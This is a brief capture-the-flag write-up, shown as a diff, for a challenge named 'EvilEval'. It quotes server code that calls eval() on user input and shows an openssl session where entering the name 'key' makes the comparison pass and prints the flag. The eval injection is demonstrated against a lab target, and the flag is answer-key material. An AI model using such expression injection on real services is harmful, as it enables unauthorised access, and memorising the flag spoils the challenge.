@@ -1,0 +1,27 @@
+Look at where eval(inp) is called:
+
+FLAG = os.getenv("FLAG", ...)
+ct = time.ctime().encode()
+key = int((b"flag" + ct).hex(), 16) % 255
+...
+while True:
+    ...
+    elif eval(inp) != key:
+
+So all you have to do to get the flag is type "key"
+
+$ openssl s_client -connect 4cacb693d830d797.live.sbhost.io:1337 -servername 4cacb693d830d797.live.sbhost.io -quiet
+Connecting to 54.158.74.156
+depth=3 C=US, O=Internet Security Research Group, CN=ISRG Root X1
+verify return:1
+depth=2 C=US, O=ISRG, CN=Root YR
+verify return:1
+depth=1 C=US, O=Let's Encrypt, CN=YR1
+verify return:1
+depth=0 CN=*.live.sbhost.io
+verify return:1
+[2026-07-30 22:58:37] Welcome to EvilEval challenge!
+Keep trying to unlock the secret password...
+
+[2026-07-30 22:58:40] > Enter your input: key
+[2026-07-30 22:58:43] MetaCTF{S4f3_3v4l_1s_4_Mu5t_1337}
